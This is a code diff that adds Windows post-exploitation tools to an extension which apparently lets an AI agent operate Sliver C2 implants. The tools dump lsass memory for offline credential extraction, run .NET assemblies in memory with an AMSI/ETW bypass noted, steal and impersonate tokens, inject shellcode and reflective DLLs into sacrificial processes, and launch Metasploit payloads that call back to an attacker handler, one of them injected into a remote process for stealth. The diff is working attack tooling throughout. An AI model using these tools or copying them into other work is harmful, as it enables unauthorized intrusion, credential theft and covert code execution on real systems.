@@ -841,6 +841,252 @@ export default async function piSliverExtension(pi: ExtensionAPI) {
     },
   });
 
+  // ---- Windows post-exploitation ------------------------------------------
+  // These wrap the BaseCommands inherited by both InteractiveSession and
+  // InteractiveBeacon, so they work on session OR beacon targets. Most are
+  // Windows-only at the implant level (Sliver returns an error on Linux).
+
+  pi.registerTool({
+    name: "sliver_process_dump",
+    label: "Sliver: process dump",
+    description:
+      "Dump a process's memory to a file on the implant. Classic use: dump lsass.exe (PID) for offline credential extraction with pypykatz/mimikatz. Windows.",
+    parameters: Type.Object({
+      ...TargetSchema,
+      pid: Type.Number({ description: "PID of the process to dump (e.g. lsass.exe)" }),
+    }),
+    async execute(_id, p) {
+      try {
+        const t = await getTarget(p);
+        const res: any = await t.processDump(p.pid);
+        const buf = toBuffer(res?.Data);
+        const dir = ensureDownloadDir();
+        const path = join(dir, `procdump-${p.pid}-${Date.now()}.dmp`);
+        writeFileSync(path, buf);
+        return jsonResult({ local_path: path, bytes: buf.length, pid: p.pid });
+      } catch (e) {
+        return errorResult(e);
+      }
+    },
+  });
+
+  pi.registerTool({
+    name: "sliver_execute_assembly",
+    label: "Sliver: execute-assembly",
+    description:
+      "Execute a .NET assembly in-memory inside a sacrificial process (AMSI/ETW bypass dependent on implant config). Uploads the assembly bytes from the operator box. Windows. Use for Rubeus, Seatbelt, SharpHound, etc.",
+    parameters: Type.Object({
+      ...TargetSchema,
+      assembly_path: Type.String({ description: "Local path to the .NET assembly (.exe) on the operator box" }),
+      args: Type.Optional(Type.Array(Type.String(), { description: "Arguments to pass to the assembly", default: [] })),
+      process: Type.Optional(
+        Type.String({ description: "Sacrificial process to host the assembly (default: notepad.exe or similar)", default: "" }),
+      ),
+    }),
+    async execute(_id, p) {
+      try {
+        const t = await getTarget(p);
+        const assembly = readFileSync(p.assembly_path);
+        const res: any = await t.executeAssembly(assembly, p.args ?? [], p.process ?? "");
+        return jsonResult({
+          output: decodeBytes(res?.Response) || decodeBytes(res?.Output),
+          response: res?.Response,
+        });
+      } catch (e) {
+        return errorResult(e);
+      }
+    },
+  });
+
+  pi.registerTool({
+    name: "sliver_impersonate",
+    label: "Sliver: impersonate",
+    description:
+      "Steal a token and impersonate the given user on the implant (Windows: LogonUser / DuplicateTokenEx). Subsequent commands run as that user until sliver_rev_to_self. Requires SeImpersonate or valid creds.",
+    parameters: Type.Object({
+      ...TargetSchema,
+      username: Type.String({ description: "Target username to impersonate (DOMAIN\\user or user)" }),
+    }),
+    async execute(_id, p) {
+      try {
+        const t = await getTarget(p);
+        return jsonResult(await t.impersonate(p.username));
+      } catch (e) {
+        return errorResult(e);
+      }
+    },
+  });
+
+  pi.registerTool({
+    name: "sliver_rev_to_self",
+    label: "Sliver: rev-to-self",
+    description: "Revert the implant's token back to its original identity after sliver_impersonate. Windows.",
+    parameters: Type.Object({ ...TargetSchema }),
+    async execute(_id, p) {
+      try {
+        const t = await getTarget(p);
+        return jsonResult(await t.revToSelf());
+      } catch (e) {
+        return errorResult(e);
+      }
+    },
+  });
+
+  pi.registerTool({
+    name: "sliver_run_as",
+    label: "Sliver: run-as",
+    description: "Spawn a process as a different user (Windows CreateProcessWithLogonW). Use for credential-reuse checks when you have plaintext creds.",
+    parameters: Type.Object({
+      ...TargetSchema,
+      username: Type.String({ description: "Username to run as (DOMAIN\\user or user)" }),
+      process: Type.String({ description: "Executable to launch (e.g. C:\\Windows\\System32\\cmd.exe)" }),
+      args: Type.String({ description: "Arguments as a single string" }),
+    }),
+    async execute(_id, p) {
+      try {
+        const t = await getTarget(p);
+        return jsonResult(await t.runAs(p.username, p.process, p.args));
+      } catch (e) {
+        return errorResult(e);
+      }
+    },
+  });
+
+  pi.registerTool({
+    name: "sliver_inject_shellcode",
+    label: "Sliver: inject shellcode (task)",
+    description:
+      "Inject raw shellcode into a process on the implant (self-inject if pid=0). Reads shellcode bytes from the operator box. Windows. Optional Sliver encoder name.",
+    parameters: Type.Object({
+      ...TargetSchema,
+      shellcode_path: Type.String({ description: "Local path to raw shellcode (.bin) on the operator box" }),
+      pid: Type.Optional(Type.Number({ description: "Target PID to inject into (0 = current/self)", default: 0 })),
+      encoder: Type.Optional(Type.String({ description: "Sliver shellcode encoder name (default none)", default: "" })),
+      rwx_pages: Type.Optional(Type.Boolean({ description: "Use RWX pages (default false)", default: false })),
+    }),
+    async execute(_id, p) {
+      try {
+        const t = await getTarget(p);
+        const shellcode = readFileSync(p.shellcode_path);
+        const res: any = await t.task(p.pid ?? 0, shellcode, p.encoder ?? "", p.rwx_pages ?? false);
+        return jsonResult({
+          output: decodeBytes(res?.Response) || decodeBytes(res?.Output),
+          response: res?.Response,
+        });
+      } catch (e) {
+        return errorResult(e);
+      }
+    },
+  });
+
+  pi.registerTool({
+    name: "sliver_sideload",
+    label: "Sliver: sideload DLL",
+    description:
+      "Reflectively load a DLL into a sacrificial process on the implant and call its exported entry point. Uploads the DLL from the operator box. Windows. Useful for BOFs/DLL tools.",
+    parameters: Type.Object({
+      ...TargetSchema,
+      lib_path: Type.String({ description: "Local path to the .dll on the operator box" }),
+      process_name: Type.String({ description: "Sacrificial process name (e.g. notepad.exe)" }),
+      args: Type.Optional(Type.Array(Type.String(), { description: "Arguments to pass", default: [] })),
+      entry_point: Type.Optional(
+        Type.String({ description: "Exported function name to call (default: empty = DllMain)", default: "" }),
+      ),
+    }),
+    async execute(_id, p) {
+      try {
+        const t = await getTarget(p);
+        const data = readFileSync(p.lib_path);
+        const res: any = await t.sideload(data, p.process_name, p.args ?? [], p.entry_point ?? "");
+        return jsonResult({
+          output: decodeBytes(res?.Response) || decodeBytes(res?.Output),
+          response: res?.Response,
+        });
+      } catch (e) {
+        return errorResult(e);
+      }
+    },
+  });
+
+  pi.registerTool({
+    name: "sliver_spawn_dll",
+    label: "Sliver: spawn DLL",
+    description:
+      "Spawn a DLL as a new process (rather than loading into an existing one) and invoke its entry point. Uploads the DLL from the operator box. Windows.",
+    parameters: Type.Object({
+      ...TargetSchema,
+      lib_path: Type.String({ description: "Local path to the .dll on the operator box" }),
+      entry_point: Type.String({ description: "Exported function name to call" }),
+      process_name: Type.String({ description: "Process name to spawn as" }),
+      args: Type.Optional(Type.Array(Type.String(), { description: "Arguments to pass", default: [] })),
+    }),
+    async execute(_id, p) {
+      try {
+        const t = await getTarget(p);
+        const data = readFileSync(p.lib_path);
+        const res: any = await t.spawnDll(data, p.entry_point, p.process_name, p.args ?? []);
+        return jsonResult({
+          output: decodeBytes(res?.Response) || decodeBytes(res?.Output),
+          response: res?.Response,
+        });
+      } catch (e) {
+        return errorResult(e);
+      }
+    },
+  });
+
+  pi.registerTool({
+    name: "sliver_msf",
+    label: "Sliver: msf (local)",
+    description:
+      "Generate and execute a Metasploit payload ON THE IMPLANT host, calling back to LHOST:LPORT. Bridges Sliver -> MSF for post-exploitation modules (hashdump, mimikatz). Windows/Linux.",
+    parameters: Type.Object({
+      ...TargetSchema,
+      payload: Type.String({ description: "MSF payload string (e.g. windows/x64/meterpreter/reverse_tcp)" }),
+      lhost: Type.String({ description: "Handler host the payload dials back to" }),
+      lport: Type.Number({ description: "Handler port" }),
+      encoder: Type.Optional(Type.String({ description: "MSF encoder (default none)", default: "" })),
+      iterations: Type.Optional(Type.Number({ description: "Encoder iterations (0 = none)", default: 0 })),
+    }),
+    async execute(_id, p) {
+      try {
+        const t = await getTarget(p);
+        return jsonResult(
+          await t.msf(p.payload, p.lhost, p.lport, p.encoder ?? "", p.iterations ?? 0),
+        );
+      } catch (e) {
+        return errorResult(e);
+      }
+    },
+  });
+
+  pi.registerTool({
+    name: "sliver_msf_remote",
+    label: "Sliver: msf-remote",
+    description:
+      "Inject a Metasploit payload into a remote process by PID on the implant (Windows). Like sliver_msf but targets a specific process for stealth/stability.",
+    parameters: Type.Object({
+      ...TargetSchema,
+      pid: Type.Number({ description: "Remote process PID to inject into" }),
+      payload: Type.String({ description: "MSF payload string" }),
+      lhost: Type.String({ description: "Handler host" }),
+      lport: Type.Number({ description: "Handler port" }),
+      encoder: Type.Optional(Type.String({ default: "" })),
+      iterations: Type.Optional(Type.Number({ default: 0 })),
+    }),
+    async execute(_id, p) {
+      try {
+        const t = await getTarget(p);
+        return jsonResult(
+          await t.msfRemote(p.pid, p.payload, p.lhost, p.lport, p.encoder ?? "", p.iterations ?? 0),
+        );
+      } catch (e) {
+        return errorResult(e);
+      }
+    },
+  });
+
+
   // ---- Jobs & listeners ---------------------------------------------------
 
   pi.registerTool({
